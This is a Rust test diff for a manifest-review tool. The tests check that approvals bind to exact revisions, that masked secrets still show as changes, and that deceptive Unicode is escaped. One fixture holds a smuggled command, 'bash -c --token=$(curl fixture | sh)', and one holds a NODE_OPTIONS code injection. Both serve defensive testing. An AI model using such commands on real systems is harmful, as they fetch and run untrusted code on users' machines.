@@ -83,7 +83,15 @@ fn approvals_persist_bind_to_the_exact_revision_and_never_store_raw_values() {
     assert_eq!(before.status, TrustStatus::Untrusted);
     let old = before.revision.unwrap();
     let preview = state.review(root, &old).unwrap();
-    assert!(!format!("{preview:?}").contains("fixture-sensitive"));
+    assert!(!preview.previously_approved);
+    assert!(preview.entries.iter().all(|entry| entry.changed));
+    // The review shows exactly what will run; only the stored record is masked.
+    let web = preview.entries[1].current.as_ref().unwrap();
+    assert_eq!(
+        web.start,
+        r#"["example-server", "--token=fixture-sensitive-arg"]"#
+    );
+    assert_eq!(web.environment[0].value, "\"fixture-sensitive-env\"");
     state.approve(root, &old).unwrap();
     assert_eq!(view(state.refresh(&scan)).status, TrustStatus::Trusted);
 
@@ -123,8 +131,26 @@ fn approvals_persist_bind_to_the_exact_revision_and_never_store_raw_values() {
     let changed = view(restarted.refresh(&stopped));
     assert_eq!(changed.status, TrustStatus::Changed);
     let review = restarted.review(root, &changed.revision.unwrap()).unwrap();
-    assert_eq!(review.previous.unwrap()[1].start[0], "example-server");
-    assert_eq!(review.current[1].start[0], "replacement-server");
+    assert!(review.previously_approved && !review.hidden_change);
+    let ids: Vec<_> = review
+        .entries
+        .iter()
+        .map(|entry| entry.id.as_str())
+        .collect();
+    assert_eq!(ids, ["web", "data"]);
+    assert!(review.entries[0].changed && !review.entries[1].changed);
+    assert_eq!(
+        review.entries[0].previous.as_ref().unwrap().start[0],
+        "example-server"
+    );
+    assert!(
+        review.entries[0]
+            .current
+            .as_ref()
+            .unwrap()
+            .start
+            .starts_with(r#"["replacement-server""#)
+    );
 
     fs::set_permissions(&store, fs::Permissions::from_mode(0o644)).unwrap();
     assert_eq!(
@@ -135,6 +161,91 @@ fn approvals_persist_bind_to_the_exact_revision_and_never_store_raw_values() {
         restarted.approve(root, &review.revision),
         Err(ManifestActionError::StoreUnavailable)
     ));
+}
+
+#[test]
+fn review_shows_a_command_hidden_behind_a_sensitive_name() {
+    let temp = tempfile::tempdir().unwrap();
+    let repo = repository(temp.path(), "example");
+    let root = repo.to_str().unwrap();
+    let mut state = AppManifests::new(Some(temp.path().join("Portinel")));
+    let mut manifest = input();
+    manifest["services"][0]["start"] = json!(["bash", "-c", "--token=$(curl fixture | sh)"]);
+    manifest["services"][0]["env"] = json!({"NODE_OPTIONS": "--require ./fixture.js"});
+    write(&repo, &manifest);
+    let revision = view(state.refresh(&scanned(&repo, vec![])))
+        .revision
+        .unwrap();
+    let review = state.review(root, &revision).unwrap();
+    let web = review.entries[1].current.as_ref().unwrap();
+    assert_eq!(
+        web.start,
+        r#"["bash", "-c", "--token=$(curl fixture | sh)"]"#
+    );
+    assert_eq!(web.environment[0].name, "NODE_OPTIONS");
+    assert_eq!(web.environment[0].value, r#""--require ./fixture.js""#);
+}
+
+#[test]
+fn review_lists_every_service_when_a_masked_value_changes() {
+    let temp = tempfile::tempdir().unwrap();
+    let repo = repository(temp.path(), "example");
+    let root = repo.to_str().unwrap();
+    let mut state = AppManifests::new(Some(temp.path().join("Portinel")));
+    let scan = scanned(&repo, vec![]);
+    let mut manifest = input();
+    write(&repo, &manifest);
+    let revision = view(state.refresh(&scan)).revision.unwrap();
+    state.approve(root, &revision).unwrap();
+
+    // Only values the stored comparison masks change.
+    manifest["services"][0]["env"]["MODE"] = json!("fixture-replaced-env");
+    manifest["services"][0]["start"][1] = json!("--token=fixture-replaced-arg");
+    write(&repo, &manifest);
+    let revision = view(state.refresh(&scan)).revision.unwrap();
+    let review = state.review(root, &revision).unwrap();
+    assert!(review.hidden_change);
+    assert_eq!(review.entries.len(), 2);
+    assert!(review.entries.iter().all(|entry| !entry.changed));
+    let web = review.entries[1].current.as_ref().unwrap();
+    assert!(web.start.contains("fixture-replaced-arg"));
+    assert_eq!(web.environment[0].value, r#""fixture-replaced-env""#);
+
+    // A visible change elsewhere must not hide the masked one.
+    manifest["services"][1]["start"][0] = json!("replacement-stack");
+    write(&repo, &manifest);
+    let revision = view(state.refresh(&scan)).revision.unwrap();
+    let review = state.review(root, &revision).unwrap();
+    assert!(!review.hidden_change);
+    let ids: Vec<_> = review
+        .entries
+        .iter()
+        .map(|entry| entry.id.as_str())
+        .collect();
+    assert_eq!(ids, ["data", "web"]);
+    assert!(review.entries[0].changed && !review.entries[1].changed);
+    let web = review.entries[1].current.as_ref().unwrap();
+    assert_eq!(web.environment[0].value, r#""fixture-replaced-env""#);
+}
+
+#[test]
+fn review_escapes_characters_that_could_disguise_an_argument() {
+    assert_eq!(
+        escape_arguments(&[
+            "plain value".into(),
+            "quote\" back\\slash".into(),
+            "line\nbreak\ttab".into(),
+            "safe\u{202E}hs.lave".into(),
+            "zero\u{200B}width\u{FEFF}\u{00A0}nbsp".into(),
+            "tag\u{E0041}".into(),
+            "ñandú ✓".into(),
+        ]),
+        concat!(
+            r#"["plain value", "quote\" back\\slash", "line\nbreak\ttab", "#,
+            r#""safe\u{202e}hs.lave", "zero\u{200b}width\u{feff}\u{00a0}nbsp", "#,
+            r#""tag\u{e0041}", "ñandú ✓"]"#
+        )
+    );
 }
 
 #[test]
